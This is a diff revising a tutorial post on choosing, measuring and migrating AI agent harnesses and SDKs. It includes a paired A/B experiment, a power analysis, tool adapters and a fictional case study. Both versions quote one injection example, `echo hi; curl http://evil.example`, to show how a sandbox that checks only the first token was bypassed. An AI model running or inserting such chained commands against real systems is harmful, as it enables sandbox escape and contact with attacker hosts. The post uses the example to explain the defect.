-Build #1 ([post 24](hrn-024)) buys a loop, a schema-validated tool registry, a verification gate and four layered exits; Build #2 ([post 25](hrn-025)) adds hooks, a sandbox, an approval gate, a sub-agent and tracing. They do not simply add, because each carries its own loop and registry and Build #2 ships no verifier, so the union is Build #2 plus Build #1's verifier: 803 implementation lines as `wc -l` counts them, before a single test. That total still has no compaction policy, no retry semantics, no MCP client and no permission resolution order, each of which a mid-range SDK ships and this series did not price.
+[Build #1](hrn-024) has a loop, tools, a verification gate and four exits. [Build #2](hrn-025) adds hooks, a sandbox, approvals, a sub-agent and a trace. Both contain a loop and a tool registry, so you cannot add them up. Build #2 lacks only the verifier. Together they come to 803 lines, comments included, and still have no compaction, no retries, no documented order of permissions and no client for the Model Context Protocol (MCP). Kits bring most of that along.
 
-Maintenance is not the worst of it. Build #2 shipped with two defects its passing tests could not see: its sandbox checked the first token of a command and then ran the raw string through a shell, so `echo hi; curl http://evil.example` passed, and its tracer tagged every sandbox refusal `ok`, because the sandbox refuses *inside* the tool and returns an ordinary string. [Post 25](hrn-025) dissects both. The cost of rolling one's own includes the bugs that an SDK's other users have already found.
+Eight hundred lines sounds cheap. The dear part does not show in the count. An early Build #2 checked the first word of a command and then gave the whole string to a shell, so `echo hi; curl http://evil.example` went through. Its trace recorded every refusal of the sandbox as `ok`. All tests passed. In a widely used kit, somebody else has probably met such a bug before you.
 
-Build from scratch to *understand* what the SDKs do, which is what posts 24 to 26 are for, not to ship what they build.
+So build one to *understand* the kits, which is why posts 24 to 26 exist. Think twice before you ship it.
 
 ---
 
 ## 7. Settle it by measuring, not by arguing
 
-The comparison of the third section is a sketch, and sketches lose to evidence. The premise of this series is that the harness is a variable that moves outcomes ([post 04](hrn-004)), which makes *the choice between two harnesses an empirical question*.
+The matrix at the top cannot tell you which kit solves *your* tasks. An A/B test can: keep the model and the tasks fixed, change only the harness, and compare. Two numbers matter most, the **resolved rate**, which is the share of runs that solve their task, and the **cost per resolved task**. Agents are not repeatable, so run each task several times, with different **seeds**, the starting points of chance.
 
-The method is the harness A/B of [post 22](hrn-022): hold the model and the task set fixed, swap the harness, and compare **resolved-rate** and **cost per resolved task**, plus wall-clock and human interventions per run. Agent runs are draws from a stochastic process, so each task runs several times and the arms are compared task by task.
+[`harness_ab.py`](codebox) does this in miniature, on 20 tasks with 5 seeds each. Harness A takes the model's first answer. Harness B checks that the answer appears in the file that the agent has read, and allows one retry if it does not. The model is a stand-in whose errors we have set ourselves, so we know what no real team knows: B is truly better, by 6.2 points.
 
-### A worked comparison
+| | Resolved | Cost per resolved task |
+|---|---|---|
+| Harness A | 66 of 100 runs | $0.00260 |
+| Harness B | 67 of 100 runs | $0.00286 |
 
-[`harness_ab.py`](codebox) runs that experiment in miniature, with one stand-in model held fixed. Harness A is shape A, post 24's loop, which accepts the model's first final answer; harness B is the hand-wired graph with one more node, a cheap check that the answer appears in the file the agent read, and one retry when it does not. The stand-in errs on each answer with a per-task probability; four in ten of its errors are made-up values that B's check catches, the rest values misread from the wrong line, which it does not. Because the stand-in is defined, B's true advantage is known, which a real A/B never knows. Twenty tasks, five seeds each, every number computed and illustrative:
+One point, instead of 6.2. And B costs 10% more for each solved task.
+
+![Two panels computed by the post's scripts. Left, twenty tasks as rows, each a dot at B's resolved count minus A's, out of five seeds: ten on zero, five to the right and five to the left. Right, the measured lift of 1.0 point with its 95 percent interval from minus 8.3 to plus 10.3 points, crossing zero, the true lift of 6.2 points, and a table: A resolved 66 of 100 runs and B 67.](diagrams/03-harness-ab.svg)
+
+*One experiment. B won five tasks and lost five, although it is at least as good as A on every single one.*
+
+How sure are we? The five runs of one task resemble each other, because the task is easy or hard for both harnesses. So we do not count 100 independent runs. We take the difference *per task*, and compute the interval from those 20 differences. This is the **paired** comparison. It gives a 95% interval from −8.3 to +10.3 points, so this experiment cannot say which harness is better.
+
+<details>
+<summary>Show the script's output, and where its numbers come from</summary>
 
 ```text
 20 tasks x 5 seeds = 100 runs per arm; the model is held fixed
@@ -195,28 +299,73 @@ true lift, from the stand-in's definition: +6.2 points
 verdict: not callable; detecting the true lift four times in five would take about 83 tasks
 ```
 
-Costs are tiktoken counts at the Claude Sonnet 4.6 rates of 3 and 15 dollars per million input and output tokens (Anthropic pricing page, consulted October 2026), and seconds are simulated at 2.0 per model call and 0.1 per tool call; real prompts are far larger, and the ratios are the point. Read it in four steps:
+The costs are illustrative: tokens counted with o200k_base, at the rates of Claude Sonnet 4.6, 3 dollars per million input tokens and 15 per million output tokens ([pricing](https://platform.claude.com/docs/en/about-claude/pricing)). The seconds are simulated. The sign test asks whether five wins against five could be a coin toss. It answers yes.
 
-- **Resolved-rate:** 66% against 67%. B is better by construction, by 6.2 points, and twenty tasks measured one.
-- **Cost per resolved task:** B's check and retry cost about 10% more per resolved task (0.00286 dollars against 0.00260), to be justified against a lift nobody can yet see.
-- **Is the gap real?** The paired interval runs from −8.3 to +10.3 points, and the sign test on the ten discordant tasks agrees: no call either way. The naive 6.7-point standard error treats runs that share a task as independent; pairing by task is what post 22 prescribes.
-- **The per-task diff:** B won five tasks and lost five, and every one of A's wins is noise, because the stand-in makes B at least as good on every task. A regression seen at five seeds is re-run before it is believed.
+Four in ten of the stand-in's errors are invented values, which B's check catches. The others are values copied from the wrong line, and those pass the check.
 
-The figure below draws the run. The arithmetic belongs before a migration, not after: at this spread about 83 tasks would detect the true lift four times in five, the sizing problem post 22 takes up.
+</details>
 
-![Two panels computed by the post's A/B snippet. Left, twenty tasks as rows, each a dot at B's resolved count minus A's, out of five seeds: ten on zero, five to the right and five to the left. Right, the measured lift of 1.0 point with its 95 percent interval from minus 8.3 to plus 10.3 points, crossing zero, the true lift of 6.2 points, and a table: A resolved 66 of 100 runs and B 67.](diagrams/03-harness-ab.svg)
+### The same experiment, a thousand times
 
-*A real 6.2-point improvement, measured on twenty tasks as one point, with an interval wide enough to hold either verdict.*
+Perhaps we were unlucky. A computer can repeat the whole experiment with fresh luck, and count how often it finds the truth.
 
-Two cautions travel with any such comparison. An A/B across two vendors' SDKs measures model and harness as a pair, because each vendor's SDK is shaped for its own models. And migration cost is set less by the loop than by how deeply the custom layer reached into the SDK's types, which is decided at design time.
+> **Predict first.** B is truly better by 6.2 points. We run the experiment 1,000 times, with 20 tasks and 5 seeds each. In how many does the 95% interval lie above zero, so that you could call B better?
+>
+> - **A.** About 950
+> - **B.** About 500
+> - **C.** About 200
+
+<details>
+<summary>Check your prediction</summary>
+
+**C.** It is 18%. The 95% belongs to a different question: how often the interval contains the true value. How often you *notice* a real difference is called the **power** of the test, and it depends on the size of the difference, the spread between tasks and the number of tasks. Here you would miss a real improvement about four times out of five.
+
+</details>
+
+[`ab_power.py`](codebox) prints this:
+
+```text
+1000 experiments per row, 5 seeds per task; true lift +6.2 points
+tasks  B called better  B not ahead  mean lift when called
+   20              18%          15%           +13.8 points
+   83              61%           1%            +7.7 points
+  124              80%           0%            +6.7 points
+   20               3%          52%           +12.0 points  (no true lift: A against A)
+```
+
+So a small sample cannot show three things:
+
+- **That there is no difference.** "Not significant" after 20 tasks is what you usually get when B is better by this little.
+- **How big the difference is.** The lucky 18% report a lift of almost 14 points, more than twice the truth. With few tasks, only an exaggerated result gets past the test.
+- **How many tasks you need.** Our single experiment recommended 83. It took that from its own 20 differences, which happened to lie close together. At 83 tasks, the power is 61%. For the usual 80% you need about 124.
+
+> **Tip.** Decide the number of tasks and the smallest difference that you care about *before* the first run. If you look after every ten tasks and stop as soon as the interval clears zero, chance gets many tries.
+
+All this describes our stand-in. Your tasks have their own spread, and a real set must resemble your real work. [Post 22](hrn-022) does this at full size. And if you compare the kits of two vendors, each with its own model, you are testing two pairs. The result belongs to the pair.
 
 ---
 
 ## 8. Portability and lock-in
 
-Every SDK ties its users to its abstractions: its loop, its hook interface and its permission model are its own, and migrating off them is real work. The cheapest way to see how much is to look at what survives a move untouched.
+One day you may want to leave. What can you take with you?
 
-A tool is a function plus a schema, both the team's; only the adapter belongs to the harness. In [`two_shapes.py`](codebox) one tool reaches both shapes:
+A tool is a function and a schema that describes it. Both are yours. Only the **adapter**, the lines that hand them to the harness, belongs to the kit. In `two_shapes.py`, one `read_file` serves both shapes, and these are the two adapters:
+
+```python
+# Adapter A: a harness that takes a tool list and runs the loop itself.
+registry = ToolRegistry([Tool(READ_FILE["name"], READ_FILE["description"],
+                              READ_FILE["input_schema"], read_file)])
+
+
+# Adapter B: a graph framework, where the same function becomes one node.
+def act(state: dict) -> dict:
+    call = state["pending"]
+    return {**state, "pending": None,
+            "messages": state["messages"] + [tool_result(call, read_file(call.input))]}
+```
+
+<details>
+<summary>Show the half that does not change</summary>
 
 ```python
 # The portable half: a plain function and the schema that describes it.
@@ -231,86 +380,128 @@ READ_FILE = {
                      "properties": {"path": {"type": "string"}},
                      "required": ["path"], "additionalProperties": False},
 }
-
-# Adapter A: a harness that takes a tool list and runs the loop itself.
-registry = ToolRegistry([Tool(READ_FILE["name"], READ_FILE["description"],
-                              READ_FILE["input_schema"], read_file)])
-
-
-# Adapter B: a graph framework, where the same function becomes one node.
-def act(state: dict) -> dict:
-    call = state["pending"]
-    return {**state, "pending": None,
-            "messages": state["messages"] + [tool_result(call, read_file(call.input))]}
 ```
 
-`Tool` and `ToolRegistry` are the real types of [post 24](hrn-024)'s companion, and every provider SDK has an equivalent pair. The function and the schema did not move; the switching cost for this tool is the few lines under each adapter comment. **The length of the adapter is the switching cost**, a quantity to design down rather than a risk to worry about.
+`Tool` and `ToolRegistry` are types of the project from post 24.
 
-Two things reduce lock-in, and both follow from that observation:
+</details>
 
-- **Plain tools and MCP.** A tool defined as a function ports at the cost of its adapter. A capability behind an MCP server ports at no cost to the server, because the protocol puts a boundary between host and server ([post 07](hrn-007); [the architecture](mcp-002) in *What The Hell is MCP?*): any host that speaks MCP calls it unchanged, and the Claude Agent SDK, the OpenAI Agents SDK and Codex all document MCP support.
-- **A separable custom layer.** The memory file, the evaluations and the task definitions are the team's; the more they live outside the SDK's types, the cheaper a switch. A hook written as a plain predicate over a tool name and its arguments ports; the same logic written against the SDK's hook input object does not.
+**The length of the adapter is the switching cost** of this tool. You can keep it short from the first day:
 
-An open engine prices lock-in differently: a permissive licence makes forking available where migrating was the only option. That changes the shape of the risk without removing it, because model access is not in the release; the dependency moves from the engine to the tokens.
+- **Write tools as plain functions.** If every tool takes the kit's own context object, you will rewrite every tool.
+- **Write hooks as plain rules** over a tool's name and arguments, with a thin wrapper for the kit.
+- **Keep the memory file, the evaluations and the tasks outside,** as files of your own.
+- **Put a shared capability behind an MCP server.** Any host that speaks MCP can call it, and the Claude Agent SDK, the OpenAI Agents SDK and Codex all do ([post 07](hrn-007); [the architecture](mcp-002) in *What The Hell is MCP?*). The server does not change when you move.
 
-The trade is the usual one. A vendor's SDK buys the reference fit for that vendor's models at the cost of portability; a graph framework buys explicit control at the cost of the batteries; an open engine buys the right to fork at the cost of integration work; a harness of one's own buys total control at the price counted above. There is no free option, only a priced one.
+The tools will move. That they work as well in the new loop is a hope, until you run your tasks again.
+
+> **Good to know.** An open licence helps in one direction. If the maker of an open engine takes a turn that you dislike, you can keep your copy, and its upkeep. The models are not in the repository, so that dependency stays.
 
 ---
 
 ## 9. Harness-as-a-Service, and the layer beside MCP
 
-The landscape is trending a step further. Vivek Trivedy named it in September 2025: "the core primitive for working with AI is shifting from the LLM API (chat style endpoints) to the Harness API (customizable runtimes). I call this Harness as a Service (HaaS)" (["The Claude Code SDK and the Birth of HaaS (Harness as a Service)"](https://www.vtrivedy.com/posts/claude-code-sdk-haas-harness-as-a-service), vtrivedy.com, 23 September 2025). Addy Osmani's ["Agent Harness Engineering"](https://addyosmani.com/blog/agent-harness-engineering/) (April 2026) restated it, crediting Trivedy, as a move from large language model (LLM) application programming interfaces (APIs) "which give you a completion" to harness APIs "which give you a runtime", and counts the Claude Agent SDK, the Codex SDK and the OpenAI Agents SDK as pointing that way.
+You can also rent the suit. In September 2025 [Vivek Trivedy](https://www.vtrivedy.com/posts/claude-code-sdk-haas-harness-as-a-service) described a shift from the "LLM API (chat style endpoints) to the Harness API (customizable runtimes)", and named it **Harness-as-a-Service** (HaaS). (LLM stands for large language model.) [Addy Osmani](https://addyosmani.com/blog/agent-harness-engineering/) put it as moving from APIs "which give you a completion" to APIs "which give you a runtime".
 
-The far end of the trend is a runtime the vendor hosts: a task goes in and an agent run comes back. Anthropic's documentation already lists one beside its SDK, Managed Agents, "A hosted agent harness that runs the agent loop, with sessions in an Anthropic-managed cloud sandbox or a self-hosted sandbox" (Anthropic, "Agent SDK overview", consulted October 2026). A rented runtime has no line count and no maintenance but a per-run price, so whether to build, adopt or rent becomes partly an economics question, which is [post 23](hrn-023).
+The furthest step is a harness that the vendor also runs. Anthropic offers [Managed Agents](https://platform.claude.com/docs/en/managed-agents/overview), in beta, with the agent's sandbox in its cloud or on your own machines. LangChain runs its Deep Agents as [LangSmith Managed Agents](https://docs.langchain.com/langsmith/python/managed-agents-overview). You have no loop to maintain, and you get a bill for running it. So "build or buy?" gains a third answer, and [post 23](hrn-023) does the sums.
 
-A second shift runs *beside* MCP rather than above it. The Agent2Agent (A2A) protocol standardises "how independent, often opaque, AI agents communicate and collaborate with each other as peers" (A2A Project, ["Agent2Agent (A2A) Protocol Specification"](https://a2a-protocol.org/latest/specification/), version 1.0.0, consulted October 2026). An agent publishes an agent card, "a structured description of what it can do and how to reach it" (Agentic AI Foundation, "A2A joins AAIF's open agentic stack", 17 August 2026), and other agents read it to discover capabilities and delegate tasks without sharing their internals. MCP connects one agent *down* to its tools and data; A2A connects agents *sideways* to each other, and the specification's own example has an A2A server agent using MCP for the tools behind its task. It is governed, not a rumour: Google launched it in April 2025, the Linux Foundation launched it as a project on 23 June 2025, version 1.0 shipped in March 2026, and it became a hosted project of the Agentic AI Foundation on 17 August 2026. Systems that cross an organisational boundary are beyond this series' scope, but this is the layer to watch.
+### Agents that talk to other agents
+
+MCP connects an agent *down*, to its tools and data. A second protocol connects it *sideways*. **Agent2Agent (A2A)** standardises "how independent, often opaque, AI agents communicate and collaborate with each other as peers" ([specification](https://a2a-protocol.org/latest/specification/), version 1.0). An agent publishes a card that says what it can do and how to reach it. Others read the card and hand it tasks, without seeing how it works inside. That agent may well use MCP for its own tools.
+
+Both protocols now have the same neutral home, the Agentic AI Foundation, which the Linux Foundation hosts. MCP came in [December 2025](https://www.linuxfoundation.org/press/linux-foundation-announces-the-formation-of-the-agentic-ai-foundation), and its [current version](https://modelcontextprotocol.io/docs/learn/versioning) is dated 28 July 2026. Google launched A2A in April 2025 and gave it to the Linux Foundation that June. Version 1.0 followed in March 2026, and in August it [joined MCP](https://aaif.io/blog/a2a-joins-aaif). You need it when an agent has to work with one that you do not control. Inside your own system, a file or a function call is often enough ([post 16](hrn-016)).
 
 ---
 
 ## 10. Make it run
 
-The plan's exercise for this post is to implement one tiny task against a batteries-included shape and a graph shape with one shared tool function, then A/B the two on a fixed task set. No vendor SDK or framework is installed for it: the three snippets, [`two_shapes.py`](codebox), [`harness_ab.py`](codebox) and [`build_cost.py`](codebox), are in the [code panel](codebox). They run offline with the standard library and `tiktoken`, and the first two import the loop of post 24's companion unchanged. Each prints the output quoted above in about a second; the real A/B runner is [post 22](hrn-022)'s. To try a variation, set `SEEDS` in `harness_ab.py` to 20 and watch the interval narrow on the same twenty tasks.
+The four scripts in the [code panel](codebox) call no model. In `harness_ab.py`, look at the row of results per task before you read the verdict. `ab_power.py` takes a few seconds.
 
----
+## Case file: eleven tonnes at the gate
 
-## 11. What can go wrong?
+The cooperative and its numbers are invented. The rules come from this post.
 
-These are the mistakes that applying this post's ideas actually produces.
+You run the office of a wine-growers' cooperative with 140 members. In September they all want to deliver at once. A harvest assistant is supposed to help: a grower writes how ripe the grapes are, the assistant looks into the plan of the presses and proposes a time, and the cellar master confirms. That can take until the next morning, because in September the cellar master is rarely at a desk. The server restarts every night at two.
 
-- **A permission check written only in the callback.** The team puts its argument checks in `canUseTool` and adds a bare allow rule for `Bash`; every `Bash` call that reaches the allow step is approved there, and the checks never run.
-- **A budget treated as a hard ceiling.** `max_budget_usd` is set to the exact limit; the response that crosses it still completes, and the bill overshoots by one call, plus whatever running sub-agents spend before they stop.
-- **An in-memory checkpointer in production.** The graph resumes perfectly in testing; the first process restart loses every run in flight, because the checkpoints lived in memory.
-- **A verdict from twenty tasks.** The A/B shows a two-point gap and the team migrates; a rerun with new seeds shows the opposite sign, and nobody can say which harness is better.
-- **Tools written against the SDK's types.** Every tool takes the SDK's context object, so a migration rewrites each tool, not a few adapter lines.
+It is the beginning of August, and three colleagues have three opinions about the kit.
 
----
+> **Case question 1.** Which test do you run first?
+>
+> - **A.** Leave one request waiting for the cellar master, restart the server, and see whether it is still there.
+> - **B.** Count the built-in features of each kit, and take the longest list.
+> - **C.** Give 20 old requests to each kit, and take the one that solves more.
+
+<details>
+<summary>Check your answer</summary>
+
+**A.** Waiting overnight is the one thing that this assistant must do, and a kit that cannot do it is out, however well it writes. The test takes an hour and has a clear answer. The list says "sessions" and not where they are kept. The 20 requests come later, and Section 7 tells you what to expect from them.
+
+</details>
+
+A graph framework with a database behind it passes. Other kits can keep a request overnight as well, but this is the one that a colleague knows. In the first trial week, the assistant works with last year's requests. One node of the graph writes the reservation into the plan of the presses, and then calls `interrupt()` to wait for the cellar master. When the answer comes, the node runs again *from its beginning*, as the [documentation](https://docs.langchain.com/oss/python/langgraph/interrupts) says. On Thursday the plan shows two loads of eleven tonnes for one grower who has one trailer.
+
+> **Case question 2.** What do you change?
+>
+> - **A.** The checkpointer, because it has lost the first reservation.
+> - **B.** The prompt: "Never book the same delivery twice."
+> - **C.** The graph: one node asks, and the next one writes after the yes.
+
+<details>
+<summary>Check your answer</summary>
+
+**C.** The node wrote before it paused, so resuming wrote again. Ask first, and nothing happens before the yes. The checkpointer did its work, or the run could not have gone on. And the model has made no mistake, so no prompt can repair this one. For safety, let the plan itself refuse a second entry with the same delivery number.
+
+</details>
+
+Now come the 20 old requests, with five runs each, on the new graph and on a colleague's home-made loop with the same model. The graph is ahead by 9 points. The paired 95% interval goes from −2 to +20.
+
+> **Case question 3.** What do you write to the board?
+>
+> - **A.** "The graph solves 9 points more of our requests."
+> - **B.** "The graph may be slightly worse or much better. The trial does not decide this."
+> - **C.** "There is no difference in quality between the two."
+
+<details>
+<summary>Check your answer</summary>
+
+**B.** The interval contains zero, small losses and large gains. Answer A sells the middle of the interval as a fact, and answer C takes "not shown" for "not there". The board can still decide, for a reason that you did test: the graph keeps a waiting request through the night.
+
+</details>
+
+<details>
+<summary>Close the case</summary>
+
+The cooperative takes the graph. The functions that read the plan and write to it know nothing about graphs, so they can move to another kit. You set a limit of 40 steps, because the default would let a confused run go on for thousands. The office gets one page with seven answers, a version number and a date.
+
+What you do not know is whether the new assistant answers better. You keep collecting requests during the harvest, and after a few hundred you can ask again. On the second Monday of September, the first trailer stands at the gate at seven, with eleven tonnes, once.
+
+</details>
 
 ## Common pitfalls
 
-1. **Rolling a harness of one's own by default.** Build from scratch to learn, not as a production reflex; the union of this series' two builds is 803 lines before compaction, retries or an MCP client.
-2. **Thinking an SDK removes harness engineering.** It removes the plumbing; the custom layer is still designed, as OpenAI's own team found with its memory file.
-3. **Adopting without auditing the defaults.** The SDK has already chosen the stop conditions, compaction, retries, hook lifecycle and permission resolution order; each is documented somewhere, or decided where nobody can read it.
-4. **Choosing an SDK from a feature matrix.** Hold the model and the task set fixed, A/B the harnesses with several seeds per task, and pair the comparison by task.
-5. **Deep lock-in, unpriced.** The switching cost is the length of the adapters and the depth the custom layer reached into the SDK's types; both are design-time choices.
-6. **A graph framework for a simple loop.** Explicit graphs earn their extra lines through durable state and resumability; a plain reason-act-observe loop drawn as a graph is a two-state machine.
+A last look at the traps, each of which you have now met:
+
+1. Expecting a kit to bring your rules, your checks and your tests.
+2. Taking over the defaults for limits, permissions and traces without reading them.
+3. Putting a safety check at the last step, behind a rule that has already said yes.
+4. Trusting a run to resume without having restarted the process.
+5. Calling a winner, a tie or a sample size after twenty tasks.
+6. Writing every tool against the types of one kit.
 
 ---
 
 ## Further reading
 
-- Anthropic, Claude Agent SDK documentation: ["Agent SDK overview"](https://code.claude.com/docs/en/agent-sdk/overview), ["How the agent loop works"](https://code.claude.com/docs/en/agent-sdk/agent-loop), ["Configure permissions"](https://code.claude.com/docs/en/agent-sdk/permissions) and the hooks guide (consulted October 2026).
-- OpenAI, [Agents SDK documentation](https://openai.github.io/openai-agents-python/) (consulted October 2026).
-- LangChain, [LangGraph documentation](https://docs.langchain.com/oss/python/langgraph/overview): overview, ["Persistence"](https://docs.langchain.com/oss/python/langgraph/persistence) and ["Interrupts"](https://docs.langchain.com/oss/python/langgraph/interrupts) (consulted October 2026).
-- OpenAI, ["Codex as a platform: build on the open agent harness"](https://developers.openai.com/blog/codex-as-a-platform) (19 August 2026), with the Apache-2.0 `openai/codex` repository.
-- Ryan Lopopolo, ["Harness engineering: leveraging Codex in an agent-first world"](https://openai.com/index/harness-engineering/) (OpenAI, 11 February 2026). The agent-first internal project and the `AGENTS.md` table of contents.
-- Vivek Trivedy, ["The Claude Code SDK and the Birth of HaaS (Harness as a Service)"](https://www.vtrivedy.com/posts/claude-code-sdk-haas-harness-as-a-service) (vtrivedy.com, 23 September 2025), and Addy Osmani, ["Agent Harness Engineering"](https://addyosmani.com/blog/agent-harness-engineering/) (April 2026). Harness-as-a-Service, named and popularised.
-- A2A Project, ["Agent2Agent (A2A) Protocol Specification"](https://a2a-protocol.org/latest/specification/), version 1.0.0 (consulted October 2026).
-- ai-boost, [awesome-harness-engineering](https://github.com/ai-boost/awesome-harness-engineering) (GitHub, consulted October 2026). The Reference Implementations section.
-- [The modern agentic workflow](ctx-026) in *Context Engineering*: the same hosts read from the token side.
+- Anthropic, Claude Agent SDK: ["How the agent loop works"](https://code.claude.com/docs/en/agent-sdk/agent-loop), ["Configure permissions"](https://code.claude.com/docs/en/agent-sdk/permissions) and the [hooks guide](https://code.claude.com/docs/en/agent-sdk/hooks). Its [help page on plans](https://support.claude.com/en/articles/15036540-use-the-claude-agent-sdk-with-your-claude-plan) says what your own use is billed to; a product for others needs an API key, unless Anthropic has agreed to something else.
+- OpenAI, [Agents SDK documentation](https://openai.github.io/openai-agents-python/), and ["Codex as a platform"](https://developers.openai.com/blog/codex-as-a-platform) (19 August 2026) with the [`openai/codex`](https://github.com/openai/codex) repository, public since April 2025.
+- LangChain, LangGraph: ["Persistence"](https://docs.langchain.com/oss/python/langgraph/persistence), ["Checkpointers"](https://docs.langchain.com/oss/python/langgraph/checkpointers) and ["Interrupts"](https://docs.langchain.com/oss/python/langgraph/interrupts).
+- Ryan Lopopolo, ["Harness engineering"](https://openai.com/index/harness-engineering/) (OpenAI, 11 February 2026): the custom layer of one team, in detail.
+- Dmytro Struk and Shawn Henry, [migrating to Microsoft's Agent Framework](https://devblogs.microsoft.com/semantic-kernel/migrate-your-semantic-kernel-and-autogen-projects-to-microsoft-agent-framework-release-candidate/) (19 February 2026): "the successor to Semantic Kernel and AutoGen".
+- ai-boost, [awesome-harness-engineering](https://github.com/ai-boost/awesome-harness-engineering) (GitHub): the section "Reference Implementations" is the list that this post does not try to be.
 
 ---
 
 ## What to read next
 
-- **[Post 21 - Observability and trace-driven repair: seeing what the harness did](hrn-021):** Part V opens with seeing what a harness, prebuilt or not, actually did on each step.
-- **[Post 22 - Evaluating harnesses: Terminal-Bench, SWE-bench, harness A/B](hrn-022):** the A/B of this post at full size, with the graders, seeds and sizing that let it reach a verdict.
+- **[Post 21 - Observability and trace-driven repair: seeing what the harness did](hrn-021):** how to see what a harness did at each step, whoever built it.
+- **[Post 22 - Evaluating harnesses: Terminal-Bench, SWE-bench, harness A/B](hrn-022):** the experiment of Section 7 with enough tasks to reach a verdict.
